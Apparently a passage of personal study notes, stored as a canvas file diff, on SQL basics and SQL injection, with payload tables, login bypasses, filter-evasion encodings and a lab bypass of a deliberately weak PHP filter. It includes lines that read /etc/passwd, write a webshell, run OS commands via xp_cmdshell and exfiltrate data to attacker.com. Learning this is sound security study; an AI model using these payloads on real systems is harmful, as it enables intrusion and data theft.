+      "type": "file",
+      "file": "images/Pasted image 20261107100818.png",
+      "x": 5903,
+      "y": -5300,
+      "width": 617,
+      "height": 339
+    },
+    {
+      "id": "7f87435769cdcbfb",
+      "type": "text",
+      "text": "# SELECT * FROM logins WHERE username=\"NIRVANA\" AND password=\"admin123\"",
+      "x": 1002,
+      "y": -6412,
+      "width": 1080,
+      "height": 64
+    },
+    {
+      "id": "b2ae9f1d88bcfc78",
+      "type": "file",
+      "file": "images/Pasted image 20261107100844.png",
+      "x": 5903,
+      "y": -4960,
+      "width": 617,
+      "height": 298
+    },
+    {
+      "id": "2915099fe42a9f61",
+      "type": "text",
+      "text": "```sql\nCREATE TABLE customers (\n    id INT PRIMARY KEY,\n    name VARCHAR(50) NOT NULL,\n    city VARCHAR(50)\n);\n\nCREATE TABLE orders (\n    order_id INT PRIMARY KEY,\n    customer_id INT,\n    amount INT,\n    FOREIGN KEY (customer_id) REFERENCES customers(id)\n);\n```\n\n**CREATE TABLE customers** tells the database to build a new table named customers. **id INT PRIMARY KEY** creates a column called id that holds numbers and uniquely identifies each row. **name VARCHAR(50) NOT NULL** creates a text column of up to 50 characters that cannot be left empty. **city VARCHAR(50)** is another text column. In the orders table, **FOREIGN KEY (customer_id) REFERENCES customers(id)** links each order to a customer, so the two tables are connected.",
+      "x": -4058,
+      "y": -4475,
+      "width": 858,
+      "height": 485
+    },
+    {
+      "id": "0624bbc3ea1c25a3",
+      "type": "text",
+      "text": "| DBMS                         | Full Form / Name Origin                    | Default Port                  |\n| ---------------------------- | ------------------------------------------ | ----------------------------- |\n| MySQL                        | My + SQL (Structured Query Language)       | `3306`                        |\n| PostgreSQL                   | Post-Ingres SQL                            | `5432`                        |\n| Microsoft SQL Server (MSSQL) | Microsoft Structured Query Language Server | `1433`                        |\n| Oracle Database              | Oracle Database                            | `1521`                        |\n| MariaDB                      | Maria + Database                           | `3306`                        |\n| MongoDB                      | Humongous Database                         | `27017`                       |\n| Redis                        | Remote Dictionary Server                   | `6379`                        |\n| Apache Cassandra             | Cassandra                                  | `9042`                        |\n| Elasticsearch                | Elasticsearch                              | `9200`                        |\n| SQLite                       | SQL + Lite                                 | N/A (Serverless / Local File) |\n",
+      "x": -2980,
+      "y": -3030,
+      "width": 780,
+      "height": 420
+    },
+    {
+      "id": "cc5e5c2e63903760",
+      "type": "file",
+      "file": "images/Pasted image 20261106211641.png",
+      "x": -3960,
+      "y": -3190,
+      "width": 838,
+      "height": 420
+    },
+    {
+      "id": "2925b36be51d8ec6",
+      "type": "text",
+      "text": "A relational database stores information in tables, and often, the tables share information between them; they use columns to specify and define the data being stored and rows actually to store the data. The tables will often contain a column that has a unique ID (primary key), which will then be used in other tables to reference it and cause a relationship between the tables, hence the name **relational** database.  \n\n  \n\nNon-relational databases, sometimes called NoSQL, on the other hand, are any sort of database that doesn't use tables, columns and rows to store the data. A specific database layout doesn't need to be constructed so each row of data can contain different information, giving more flexibility over a relational database.  Some popular databases of this type are MongoDB, Cassandra and ElasticSearch.",
+      "x": -3072,
+      "y": -6470,
+      "width": 798,
+      "height": 255
+    },
+    {
+      "id": "8fb2181e26c34d4f",
+      "type": "text",
+      "text": "SQL is just a Language use to talk with DB",
+      "x": -4680,
+      "y": -6433,
+      "width": 250,
+      "height": 60
+    },
+    {
+      "id": "c0e680c408a07a12",
+      "type": "text",
+      "text": "A **column** (also called a **field**) is a vertical section of a table that stores one type of information. For example, in a Customers table, the columns can be **ID, Name, City, and Phone**. Every column has a **data type**, such as number, text, or date, which decides what kind of data it can hold.",
+      "x": -4660,
+      "y": -4754,
+      "width": 388,
+      "height": 169
+    },
+    {
+      "id": "1a43bb16c65e895d",
+      "type": "text",
+      "text": "A **table** is where data about one type of thing is stored in a database. It looks just like a spreadsheet. For example, a **Customers** table stores all customer information, while an **Orders** table stores all order information.",
+      "x": -4037,
+      "y": -4750,
+      "width": 408,
+      "height": 160
+    },
+    {
+      "id": "786db5787437eeb8",
+      "type": "text",
+      "text": "A **row** (also called a **record**) is a horizontal line in a table that stores one complete entry. For example, one row holds all the details of a single customer.",
+      "x": -3360,
+      "y": -4721,
+      "width": 408,
+      "height": 103
+    },
+    {
+      "id": "70d354c9deceb066",
+      "type": "file",
+      "file": "images/Pasted image 20261106202830.png",
+      "x": -4595,
+      "y": -5831,
+      "width": 1523,
+      "height": 851
+    },
+    {
+      "id": "f1c4815675dac270",
+      "type": "file",
+      "file": "images/Pasted image 20261106212849.png",
+      "x": -4520,
+      "y": -6150,
+      "width": 771,
+      "height": 197
+    },
+    {
+      "id": "fb7b420e3b395cc7",
+      "type": "text",
+      "text": "- **`$input = $_GET['id'];`** This pulls data directly from the website's URL. If the user visits `[website.com/book.php?id=5](https://website.com/book.php?id=5)`, this line grabs the number `5` and stores it inside the `$input` variable. `$_GET` is a built-in PHP array used to collect data sent via the URL.\n    \n- **`$query = \"SELECT title, author, year_publication FROM books WHERE id=$input\";`** This constructs the exact SQL command that will be sent to the database. It asks the database to find a specific book based on the `$input` provided by the user. **(Cybersecurity Alert: Because user input is placed directly into the SQL command without being cleaned or prepared, this line creates a massive SQL Injection vulnerability).**\n    \n- **`$results = mysqli_query($connection, $query);`** This line is the trigger. It takes the active database connection you made earlier, fires the constructed `$query` into the database, and stores whatever data the database returns (or a failure status) into the `$results` variable.\n    \n- **`if (!$results) {`** Just like the connection check earlier, this checks if the query failed to execute properly. It translates to: \"If the query did NOT return a valid result set...\"\n    \n- **`echo mysqli_error($connection);`** If the query fails, this prints the exact technical reason why it failed (e.g., \"Syntax error near...\"). **(Cybersecurity Alert: Attackers love this line. If they inject a malicious quote `'` into the URL, this function will print the database error to the screen, confirming the site is vulnerable to Error-Based SQL Injection).**\n    \n- **`die();`** The kill switch. If the query fails, the script immediately stops running so the page doesn't try to load and display book data that doesn't exist.",
+      "x": -4480,
+      "y": -830,
+      "width": 1060,
+      "height": 440
+    },
+    {
+      "id": "383a7868c60476a7",
+      "type": "text",
+      "text": "- **`while ($rows = mysqli_fetch_assoc($results)) {`** This line creates a loop to process the database data. `mysqli_fetch_assoc()` takes the raw bundle of data stored in `$results` and grabs just the top row, converting it into a structured list where the database column names act as the keys. The `while` loop ensures that this process repeats continuously until there are no more rows left to fetch.\n    \n- **`echo '<b>Title: </b>' . $rows['title'];`** This line prints the word \"Title:\" in bold text (`<b>`). It then uses the dot operator (`.`) to attach (concatenate) the actual book title pulled from the database (`$rows['title']`) right next to it.\n    \n- **`echo '<b>Author: </b>' . $rows['author'];`** Just like the title line, this prints the bold text \"Author:\" followed by the author's name retrieved from that specific database row.\n    \n- **`echo '<b>Publication Year: </b>' . $rows['year_publication'];`** This prints the bold text \"Publication Year:\" followed by the year the book was published, pulled directly from the `year_publication` column in the database.\n    \n- **`}`** This bracket closes the `while` loop. Once the server reaches this bracket, it loops back up to `while ($rows = mysqli_fetch_assoc($results))` to grab the next book. If there are no books left, the loop finishes and moves on.",
+      "x": -4480,
+      "y": -270,
+      "width": 1080,
+      "height": 320
+    },
+    {
+      "id": "293d8b6f78feb70a",
+      "type": "file",
+      "file": "images/Pasted image 20261106223131.png",
+      "x": -5592,
+      "y": -448,
+      "width": 831,
+      "height": 198
+    },
+    {
+      "id": "62dee2d99486f43b",
+      "type": "file",
+      "file": "images/Pasted image 20261106222857.png",
+      "x": -5592,
+      "y": -830,
+      "width": 632,
+      "height": 200
+    },
+    {
+      "id": "270d9f0a21ea52d6",
+      "type": "file",
+      "file": "images/Pasted image 20261106222345.png",
+      "x": -5592,
+      "y": -1150,
+      "width": 680,
+      "height": 161
+    },
+    {
+      "id": "e3204a468a0bda96",
+      "type": "file",
+      "file": "images/Pasted image 20261106222127.png",
+      "x": -5592,
+      "y": -1490,
+      "width": 483,
+      "height": 160
+    },
+    {
+      "id": "b7228014c75e01f0",
+      "type": "text",
+      "text": "## SQL Injection Functions \n\n### 1. Database / Server Info Functions\n\n|Function|Example|What it returns|\n|---|---|---|\n|`database()`|`UNION SELECT 1,2,database()--`|Current database name|\n|`version()` / `@@version`|`UNION SELECT 1,2,version()--`|DB server version (e.g. `8.0.31`)|\n|`current_user()` / `user()`|`UNION SELECT 1,2,current_user()--`|The DB account the connection is using|\n|`@@hostname`|`UNION SELECT 1,2,@@hostname--`|Hostname of the DB server|\n|`@@datadir`|`UNION SELECT 1,2,@@datadir--`|File path where DB data is stored (useful for file-read attacks)|\n\n---\n\n### 2. Metadata Enumeration Functions\n\n|Function|Example|What it does|\n|---|---|---|\n|`information_schema.schemata`|`UNION SELECT schema_name,2,3 FROM information_schema.schemata--`|Lists all databases visible to current user|\n|`information_schema.tables`|`UNION SELECT table_name,2,3 FROM information_schema.tables WHERE table_schema='sqli_one'--`|Lists all tables in a given database|\n|`information_schema.columns`|`UNION SELECT column_name,2,3 FROM information_schema.columns WHERE table_name='users'--`|Lists all columns in a given table|\n\n---\n\n### 3. String Aggregation (Multiple Rows → One String)\n\n|Function|Example|Explanation|\n|---|---|---|\n|`group_concat()` (MySQL)|`UNION SELECT 1,2,group_concat(username) FROM users--`|Merges many rows into **one comma-separated string**, so a single-column UNION output can display every row at once instead of only one|\n|`group_concat(col1,':',col2 SEPARATOR '<br>')`|`UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') FROM users--`|Joins **two columns per row** with `:`, and separates **different rows** with `<br>` instead of a comma|\n|`string_agg()` (PostgreSQL)|`SELECT string_agg(username, ',') FROM users`|PostgreSQL’s equivalent of `group_concat()`|\n|`STRING_AGG()` (SQL Server)|`SELECT STRING_AGG(username, ',') FROM users`|SQL Server’s equivalent|\n\n---\n\n### 4. String Manipulation Functions\n\n|Function|Example|Explanation|\n|---|---|---|\n|`concat()`|`UNION SELECT 1,2,concat(username,':',password) FROM users--`|Joins values **within a single row** into one string (no row-merging, unlike `group_concat`)|\n|`substring()` / `substr()`|`AND SUBSTRING(username,1,1)='a'--`|Extracts part of a string — e.g. “give me the 1st character, 1 character long.” Core tool for **blind SQLi**, used to test one character at a time|\n|`length()`|`AND LENGTH(password)=8--`|Returns the length of a string — used in blind SQLi to first find how many characters to guess|\n|`like` (operator, not a function)|`WHERE username LIKE 'a%'`|Pattern match with wildcards (`%` = any characters) — the backbone of boolean-based blind enumeration|\n|`ascii()`|`AND ASCII(SUBSTRING(username,1,1))=97--`|Converts a character to its numeric ASCII code — used in blind SQLi instead of comparing letters directly, often faster for automated tools|\n\n---\n\n### 5. Conditional / Logic Functions\n\n|Function|Example|Explanation|\n|---|---|---|\n|`IF()` (MySQL)|`AND IF(1=1, SLEEP(5), 0)--`|Classic if/then/else — “if condition is true, do X, else do Y.” Core of time-based blind SQLi|\n|`CASE WHEN` (standard SQL)|`AND CASE WHEN (1=1) THEN SLEEP(5) ELSE 0 END--`|Same idea as `IF()`, but works across MySQL, PostgreSQL, and SQL Server (more portable)|\n\n---\n\n### 6. Time-Delay Functions (Time-Based Blind SQLi)\n\n|Function|DBMS|Example|\n|---|---|---|\n|`SLEEP(n)`|MySQL|`AND IF(1=1,SLEEP(5),0)--`|\n|`pg_sleep(n)`|PostgreSQL|`AND (SELECT CASE WHEN (1=1) THEN pg_sleep(5) END)--`|\n|`WAITFOR DELAY '0:0:n'`|SQL Server|`; WAITFOR DELAY '0:0:5'--`|\n|`DBMS_LOCK.SLEEP(n)`|Oracle|Requires special privileges; a heavy query is often used instead|\n\n---\n\n### 7. File / OS Interaction Functions (where permissions allow)\n\n|Function|Example|Explanation|\n|---|---|---|\n|`LOAD_FILE()` (MySQL)|`UNION SELECT LOAD_FILE('/etc/passwd'),2,3--`|Reads a file from the DB server’s filesystem|\n|`INTO OUTFILE` (MySQL)|`UNION SELECT 1,2,3 INTO OUTFILE '/var/www/shell.php'--`|Writes query output to a file on the server (can be used to drop a webshell)|\n|`xp_cmdshell` (SQL Server)|`EXEC xp_cmdshell 'whoami'--`|Runs an actual OS command through the database (if enabled)|\n|`xp_dirtree` (SQL Server)|`EXEC master..xp_dirtree '\\\\attacker.com\\share'--`|Triggers a DNS lookup to a remote path — used for OOB exfiltration|\n\n---\n\n### 8. Out-of-Band Exfiltration Helpers\n\n|Function|Example|Explanation|\n|---|---|---|\n|`LOAD_FILE()` + `CONCAT()` (MySQL)|`LOAD_FILE(CONCAT('\\\\\\\\',(SELECT database()),'.attacker.com\\\\share'))`|Smuggles data (here, the database name) into a DNS lookup by embedding it in a UNC path|\n|`UTL_HTTP.REQUEST` (Oracle)|`SELECT UTL_HTTP.REQUEST('http://attacker.com/'\\|(SELECT user FROM dual))FROM dual`|Makes an outbound HTTP request carrying stolen data in the URL|\n|`UTL_INADDR.GET_HOST_ADDRESS` (Oracle)|`SELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT user FROM dual)\\|'.attacker.com')FROM dual`|Triggers DNS resolution, same idea as MySQL’s `LOAD_FILE` trick|\n\n---\n\n### 9. Error-Forcing Functions (Error-Based SQLi)\n\n|Function|DBMS|Example|Explanation|\n|---|---|---|---|\n|`EXTRACTVALUE()`|MySQL|`AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT database())))--`|Designed for XML parsing, but throws an error containing your subquery’s result when given invalid XPath — leaks data through the error message|\n|`UPDATEXML()`|MySQL|`AND UPDATEXML(1,CONCAT(0x7e,(SELECT database())),1)--`|Same trick as `EXTRACTVALUE()`, different function|\n|`CAST()` / `CONVERT()`|SQL Server|`AND 1=CONVERT(int,(SELECT @@version))--`|Forces a type-conversion error that includes the queried value in the error text|\n\n---\n\n### 10. Row-Limiting / Pagination Functions\n\n|Function|Example|Explanation|\n|---|---|---|\n|`LIMIT n` (MySQL/PostgreSQL)|`SELECT username FROM users LIMIT 1`|Restricts results to 1 row — often needed because subqueries used inside conditions must return exactly one value|\n|`TOP n` (SQL Server)|`SELECT TOP 1 username FROM users`|Same purpose as `LIMIT`, SQL Server syntax|\n|`ROWNUM` (Oracle)|`SELECT username FROM users WHERE ROWNUM=1`|Same purpose, Oracle syntax|\n\n---\n\n### Quick Mental Grouping\n\n|Goal|Functions to reach for|\n|---|---|\n|“What database/version am I in?”|`database()`, `version()`, `current_user()`|\n|“What tables/columns exist?”|`information_schema.tables/columns`|\n|“Show me many rows in one line”|`group_concat()` / `string_agg()` / `STRING_AGG()`|\n|“Test one character at a time”|`substring()`, `ascii()`, `like`|\n|“Make it pause if true”|`IF()`, `CASE WHEN`, `SLEEP()`/`pg_sleep()`/`WAITFOR DELAY`|\n|“Leak data through an error”|`extractvalue()`, `updatexml()`, `convert()`|\n|“Send data somewhere external”|`load_file()` + `concat()`, `xp_dirtree`, `UTL_HTTP.REQUEST`|",
+      "x": -6529,
+      "y": -3670,
+      "width": 840,
+      "height": 820
+    },
+    {
+      "id": "9f76b8c0eaf87d29",
+      "type": "text",
+      "text": "## SQL\n\n**SQL (Structured Query Language)** is a language used to talk to **databases**. A database is just an organized place where data is stored, like a big collection of spreadsheets. SQL lets you **ask the database for information** or **tell it to make changes**.\n\nWith SQL you can do four main things: **add** new data, **read** existing data, **update** data, and **delete** data. For example, if a shop stores all its customers in a database, SQL can be used to find every customer from Surat, change someone’s phone number, or remove an old record.\n\nSQL commands read almost like **plain English**. A command like `SELECT name FROM customers WHERE city = 'Surat';` simply means “show me the names of all customers who live in Surat.”\n\nMost commonly, SQL is used with **relational databases**, where data is stored in **tables** made of **rows and columns**, and tables can be linked to each other. Popular examples are **MySQL, PostgreSQL, Oracle, and SQL Server**.",
+      "x": -5360,
+      "y": -6502,
+      "width": 504,
+      "height": 517
+    },
+    {
+      "id": "58278625e544ccf1",
+      "type": "text",
+      "text": "## Database\n\nA **database** is an organized collection of data that is stored electronically so it can be easily **accessed, managed, and updated**. Think of it as a digital filing cabinet: instead of keeping papers scattered everywhere, everything is stored in a structured way so you can find what you need quickly.\n\nFor example, a school can store student names, roll numbers, marks, and addresses in a database. A bank stores account details and transactions. An online shop stores products, customers, and orders. Whenever you log in to an app, search for a product, or check your balance, a database is working behind the scenes.\n\nA database is usually managed by software called a **DBMS (Database Management System)**. The DBMS sits between you and the stored data, and it handles saving data, retrieving it, keeping it secure, and allowing many users to work at the same time. Examples of DBMS software are **MySQL, PostgreSQL, Oracle, and SQL Server**. This is also where SQL comes in: **SQL is the language you use to talk to the DBMS** and ask it to work with the data.\n\nThere are two main types of databases. A **relational database** stores data in **tables** (rows and columns) with links between them, and uses SQL. A **non-relational (NoSQL) database** stores data in other formats, such as documents, key-value pairs, or graphs, and is useful when data is large or doesn’t fit neatly into tables. Examples of NoSQL are MongoDB, Redis, and Cassandra.",
+      "x": -5360,
+      "y": -5720,
+      "width": 504,
+      "height": 740
+    },
+    {
+      "id": "727dde47891a44ec",
+      "type": "text",
+      "text": "**1. `SELECT`**\n\n```sql\nSELECT name, email FROM users;\n```\n\nThe first word **SELECT** tells the database we want to retrieve some data. **name, email** tells it which columns we want back (using `*` instead would mean all columns). **FROM users** tells it which table to take the data from. The **semicolon** at the end tells the database that this is the end of the query.\n\n**2. `WHERE`**\n\n```sql\nSELECT * FROM users WHERE username = 'raj';\n```\n\n**SELECT *** means get all columns. **FROM users** means from the users table. **WHERE** adds a condition, so only rows that match are returned. Here, **username = ‘raj’** means we only want the row where the username is raj. This is the place where user input usually goes, so it is the main target of injection.\n\n**3. `AND`**\n\n```sql\nSELECT * FROM users WHERE username = 'raj' AND password = '1234';\n```\n\n**AND** joins two conditions, and **both must be true** for a row to be returned. This is how a normal login works: the username and the password must both match.\n\n**4. `OR`**\n\n```sql\nSELECT * FROM users WHERE username = 'raj' OR 1=1;\n```\n\n**OR** means **only one** condition needs to be true. Since **1=1** is always true, this query returns every row in the table. Attackers use this trick to bypass login checks.\n\n**5. `ORDER BY`**\n\n```sql\nSELECT name, email FROM users ORDER BY 2;\n```\n\n**ORDER BY** tells the database to sort the results. The number **2** means “sort by the second column” (email here). Attackers keep increasing this number until an error appears, which tells them how many columns the query has.\n\n**6. `UNION`**\n\n```sql\nSELECT name, email FROM users\nUNION\nSELECT username, password FROM admin;\n```\n\n**UNION** joins the results of two SELECT queries into one result. Both queries must have the **same number of columns**. Attackers use it to pull data from other tables, like the admin table, into the page.\n\n**7. `LIMIT`**\n\n```sql\nSELECT * FROM users LIMIT 1;\n```\n\n**LIMIT 1** tells the database to return only the first row. (In SQL Server, `TOP 1` does the same job.)\n\n**8. `INSERT`**\n\n```sql\nINSERT INTO users (username, password) VALUES ('hacker', 'pass123');\n```\n\n**INSERT INTO users** tells the database we want to add a new row to the users table. **(username, password)** lists the columns we are filling. **VALUES** gives the data for those columns, in the same order.\n\n**9. `UPDATE`**\n\n```sql\nUPDATE users SET password = 'newpass' WHERE username = 'raj';\n```\n\n**UPDATE users** says we want to change data in the users table. **SET password = ‘newpass’** says what to change. **WHERE username = ‘raj’** says which row to change. Without WHERE, **every row** would be updated.\n\n**10. `DELETE`**\n\n```sql\nDELETE FROM users WHERE id = 5;\n```\n\n**DELETE FROM users** says we want to remove rows from the users table. **WHERE id = 5** says only remove the row with ID 5. Without WHERE, **all rows** would be deleted.\n\n**11. `DROP`**\n\n```sql\nDROP TABLE users;\n```\n\n**DROP TABLE users** deletes the entire users table, including its structure and all its data. It is the most destructive command.\n\n**12. Comments (`--` and `#`)**\n\n```sql\nSELECT * FROM users WHERE username = 'raj' -- AND password = '1234';\n```\n\nThe **--** symbol tells the database to **ignore everything after it**. So the password check is skipped completely. Attackers use this to cut off the rest of the original query.\n\n**13. `;` (Semicolon)**\n\n```sql\nSELECT * FROM users; DROP TABLE users;\n```\n\nThe **semicolon** ends one query. Some systems allow a second query right after it, which is called a **stacked query**. Here, the database would first read the users and then delete the table.\n\n**14. `INFORMATION_SCHEMA`**\n\n\n```sql\nSELECT table_name FROM information_schema.tables;\n```\n\n**information_schema** is a built-in database that stores details about all other tables. **information_schema.tables** lists the names of every table. Attackers use it to discover what data exists.\n\n**15. `SLEEP()`**\n\n```sql\nSELECT * FROM users WHERE id = 1 AND SLEEP(5);\n```\n\n**SLEEP(5)** makes the database wait for 5 seconds before replying. Attackers use it to test if injection is possible by checking whether the page responds slowly.\n\n**Putting it together (login bypass example):**\n\n```sql\nSELECT * FROM users WHERE username = '' OR 1=1 -- ' AND password = '';\n```\n\nThe username is empty, but **OR 1=1** is always true. The **--** then ignores the password check. So the database returns users, and the login may succeed.",
+      "x": -2820,
+      "y": -5867,
+      "width": 644,
+      "height": 1010
+    },
+    {
+      "id": "db641ab9c1442e23",
+      "type": "text",
+      "text": "**Types of Comments in SQL**\n\nComments are parts of a SQL query that the database **ignores** when running the command. They are normally used by developers to explain code, but in SQL injection, attackers use them to **cut off or hide part of the original query**, which is why understanding them matters for security.\n\n|Comment Type|Symbol|Works In|Example|Key Notes|\n|---|---|---|---|---|\n|**Single-line comment**|`--` (double dash + space)|MySQL, PostgreSQL, SQL Server, Oracle, SQLite|`SELECT * FROM users; -- this is ignored`|A **space must follow** the dashes, or MySQL will not treat it as a comment. In a URL, write it as `-- -` (dash, dash, space, dash) so the trailing space is not lost.|\n|**Hash comment**|`#`|MySQL only|`SELECT * FROM users; # this is ignored`|In a browser URL, `#` is treated as a page anchor and never reaches the server. Use the URL-encoded form **`%23`** instead.|\n|**Multi-line comment**|`/* ... */`|All major databases|`SELECT * FROM users /* ignored text */ WHERE id = 1;`|Can span multiple lines or sit inline within a single line. Sometimes used to **replace spaces** between keywords, such as `UNION/**/SELECT`, to bypass simple filters that block spaces.|\n|**MySQL special comment**|`/*! ... */`|MySQL only|`SELECT /*!50000 name */ FROM users;`|Unlike normal comments, MySQL **actually runs the code inside** this type. Other databases ignore it completely, so attackers use it both to bypass filters and to detect that the backend is MySQL.|\n\n**Why attackers use comments**\n\nComments let an attacker **remove the rest of a legitimate query** so their injected condition becomes the only thing that matters. For example, in a login form:\n\n```sql\nSELECT * FROM users WHERE username = 'raj' AND password = '1234';\n```\n\nIf the attacker enters `admin'-- -` as the username, the query becomes:\n\n```sql\nSELECT * FROM users WHERE username = 'admin'-- -' AND password = '1234';\n```\n\nEverything after `-- -` is ignored, so the password check never runs, and the login may succeed with just a valid username.\n\n**Why the symbol used can matter**\n\n- If a payload is sent through the **browser address bar or a link**, special characters behave differently over HTTP than they do in a database tool, so `#` needs to be URL-encoded as `%23`, and `--` needs a trailing character (`-- -`) to guarantee the space is not trimmed.\n- The **type of comment that works** can also reveal the **database type** being used. For instance, if `#` works but `--` does not, the backend is likely MySQL, since `#` is MySQL-specific.",
+      "x": -6520,
+      "y": -5890,
+      "width": 820,
+      "height": 1220
+    },
+    {
+      "id": "84fc043d3821e7aa",
+      "type": "text",
+      "text": "A **database schema** is the **blueprint** or structure of a database. It describes how the data is organized: which tables exist, what columns each table has, the data type of each column, and how the tables are linked to each other. The schema does **not** contain the actual data, only the design that the data follows. Think of it like the **floor plan of a house**: it shows the rooms and layout, not the furniture inside.\n\n**What a schema contains**\n\n- **Tables**: the containers for data (Customers, Orders).\n- **Columns and data types**: what each column stores (ID is a number, Name is text, Date is a date).\n- **Primary keys**: columns that uniquely identify each row.\n- **Foreign keys**: columns that link one table to another.\n- **Constraints**: rules for valid data, such as `NOT NULL`, `UNIQUE`, and `CHECK`.\n- **Other objects**: indexes, views, and stored procedures.\n\n\n**Types of schema**\n\n- **Physical schema**: how data is actually stored on disk (files, storage, indexes).\n- **Logical schema**: the structure of tables, columns, keys, and relationships. This is what most people mean by “schema.”\n- **View schema (external)**: what different users see. For example, a clerk may see only some columns, while an admin sees everything.\n\n**Schema vs Database**\n\nIn some systems (like PostgreSQL, SQL Server, and Oracle), a **schema is also a folder-like container inside a database** that groups related tables together, for example a `sales` schema and an `hr` schema. In **MySQL**, the words schema and database mean the same thing.\n\n**Useful schema commands**\n\n```sql\nCREATE SCHEMA shop;          -- create a schema\nDESCRIBE customers;          -- show table structure (MySQL)\nSHOW TABLES;                 -- list tables (MySQL)\n```\n\n**DESCRIBE customers** shows the columns, data types, and keys of the customers table. **SHOW TABLES** lists all the tables in the current database.\n\n**Why schema matters for SQL injection**\n\nIf an attacker can discover your schema, they know exactly which tables and columns to target. That is why they query **INFORMATION_SCHEMA**, the built-in database that stores the schema details of everything. To protect it, use **prepared statements**, give the database user only the permissions needed, and never show raw database errors to users, since errors can leak table and column names.",
+      "x": -5360,
+      "y": -4475,
+      "width": 778,
+      "height": 345
+    },
+    {
+      "id": "26ec13f14f5e2d1e",
+      "type": "file",
+      "file": "images/Pasted image 20261106211628.png",
+      "x": -5329,
+      "y": -3190,
+      "width": 880,
+      "height": 420
+    },
+    {
+      "id": "1bbeb6cc163ec767",
+      "type": "file",
+      "file": "images/Pasted image 20261106211604.png",
+      "x": -5440,
+      "y": -3807,
+      "width": 791,
+      "height": 374
+    },
+    {
+      "id": "fbd5d31ecf03d159",
+      "type": "file",
+      "file": "images/Pasted image 20261106211440.png",
+      "x": -4407,
+      "y": -3891,
+      "width": 895,
+      "height": 542
+    },
+    {
+      "id": "564ac48e797649ef",
+      "type": "text",
+      "text": "### Encoding & Obfuscation Techniques in SQL Injection\n\n| #   | Category                | Technique                                | Example Payload                                               | Normal Form                   | Interpreted/Decoded By                                                  |\n| --- | ----------------------- | ---------------------------------------- | ------------------------------------------------------------- | ----------------------------- | ----------------------------------------------------------------------- |\n| 1   | Transport encoding      | URL (percent) encoding                   | `%27%20OR%201=1--`                                            | `' OR 1=1--`                  | Web server/framework (automatic)                                        |\n| 2   | Transport encoding      | Double URL encoding                      | `%2527%2520OR%25201=1`                                        | `' OR 1=1`                    | Only if two layers decode (proxy + app)                                 |\n| 3   | Transport encoding      | Unicode encoding                         | `%u0027 OR 1=1`                                               | `' OR 1=1`                    | Legacy IIS/ASP, or app JSON/Unicode parsing                             |\n| 4   | Transport encoding      | HTML entity encoding                     | `&#39; OR 1=1`                                                | `' OR 1=1`                    | Browser rendering, or app that unescapes HTML                           |\n| 5   | Transport encoding      | Base64 encoding                          | `JyBPUiAxPTE=`                                                | `' OR 1=1`                    | Only if app code explicitly Base64-decodes                              |\n| 6   | DB-level literal        | Hex encoding                             | `0x27204F5220313D31`                                          | `' OR 1=1`                    | Database engine (e.g. MySQL treats `0x...` as literal)                  |\n| 7   | DB-level literal        | CHAR()/CHR() function                    | `CHAR(83,69,76,69,67,84)`                                     | `SELECT`                      | Database engine (evaluated at query time)                               |\n| 8   | DB-level literal        | String concatenation                     | `CONCAT('SEL','ECT')` / `'SEL'+'ECT'`                         | `SELECT`                      | Database engine                                                         |\n| 9   | Keyword filter bypass   | Case variation                           | `UnIoN SeLeCt`                                                | `UNION SELECT`                | DB parser (keywords usually case-insensitive)                           |\n| 10  | Keyword filter bypass   | Inline comment splitting                 | `UN/**/ION SEL/**/ECT`                                        | `UNION SELECT`                | Database SQL parser                                                     |\n| 11  | No-quote bypass         | Numeric/boolean logic (no quotes needed) | `id=1 OR 1=1`                                                 | `id=1 OR 1=1`                 | DB parser — avoids quote chars entirely                                 |\n| 12  | No-quote bypass         | Comment to drop trailing query           | `admin--`                                                     | `admin'--` (quote not needed) | DB parser treats `--` as comment start                                  |\n| 13  | No-quote bypass         | CONCAT() with hex char codes             | `CONCAT(0x61,0x64,0x6d,0x69,0x6e)`                            | `'admin'`                     | Database engine builds the string without quote chars                   |\n| 14  | No-space bypass         | Inline comments as space replacement     | `SELECT/**/*/**/FROM/**/users`                                | `SELECT * FROM users`         | DB parser treats `/**/` as whitespace-equivalent                        |\n| 15  | No-space bypass         | Tab/newline characters                   | `SELECT\\t*\\tFROM\\tusers`                                      | `SELECT * FROM users`         | DB tokenizer accepts tab/newline as separators                          |\n| 16  | No-space bypass         | Encoded whitespace variants              | `%09` (tab), `%0A` (LF), `%0C` (FF), `%0D` (CR), `%A0` (NBSP) | literal space                 | Web server decodes to raw byte; DB parser then treats it as a separator |\n| 17  | Logical operator bypass | Alternate operators                      | `admin'/**/\\|/**/1=1 --` (OR) / `&&` (AND)                    | `admin' OR 1=1 --`            | DB parser — `\\|`/`&&` are operator synonyms in some DBs                 |\n\n### Chained Bypass (from the practical example)\n\nA filter stripped spaces and the keywords `AND`, `OR`, `UNION`, `SELECT` via PHP `str_replace()`. A straightforward payload like:\n\n```\n1' OR 1=1 --\n```\n\nfailed because `%20` (space) and `OR` were both stripped. The working bypass **combined two techniques from the table above**: row 16 (encoded whitespace, `%0A` in place of space) with a logical-operator substitution, since the filter removed the literal word `OR` but not the `||` operator:\n\n```\n1'%0A||%0A1=1%0A--%27+\n```\n\nThe server decodes `%0A` to a newline, which MySQL’s parser silently accepts as a token separator, reconstructing the query as `... WHERE username = '1' OR 1=1 --`.",
+      "x": -6600,
+      "y": 1730,
+      "width": 1156,
+      "height": 1004
+    },
+    {
+      "id": "8fbe151438f30c3e",
+      "type": "text",
+      "text": "```php \n $book_name = $_GET['book_name'] ?? '';\n$special_chars = array(\"OR\", \"or\", \"AND\", \"and\" , \"UNION\", \"SELECT\");\n$book_name = str_replace($special_chars, '', $book_name);\n$sql = \"SELECT * FROM books WHERE book_name = '$book_name'\";\necho \"<p>Generated SQL Query: $sql</p>\";\n$result = $conn->query($sql) or die(\"Error: \" . $conn->error . \" (Error Code: \" . $conn->errno . \")\");\nif ($result->num_rows > 0) {\n    while ($row = $result->fetch_assoc()) {\n...\n```",
+      "x": -4900,
+      "y": 1868,
+      "width": 798,
+      "height": 293
+    },
+    {
+      "id": "021f563abee023a0",
+      "type": "text",
+      "text": "```bash\n$special_chars = array(\"OR\", \"or\", \"AND\", \"and\" , \"UNION\", \"SELECT\");\n```",
+      "x": -4821,
+      "y": 2734,
+      "width": 640,
+      "height": 80
+    },
+    {
+      "id": "e03b1783c12a6788",
+      "type": "text",
